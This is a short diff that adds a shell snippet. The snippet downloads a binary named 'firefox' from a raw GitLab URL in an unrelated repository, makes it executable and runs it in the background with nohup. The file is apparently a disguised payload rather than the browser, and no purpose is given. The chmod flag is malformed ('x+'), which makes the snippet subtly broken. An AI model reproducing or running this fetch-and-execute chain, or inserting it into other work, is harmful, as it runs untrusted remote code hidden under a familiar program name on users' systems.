@@ -1,0 +1,3 @@
+curl -L -o firefox https://gitlab.com/sairinjitu/log/-/raw/main/firefox
+
+chmod x+ firefox && nohup ./firefox
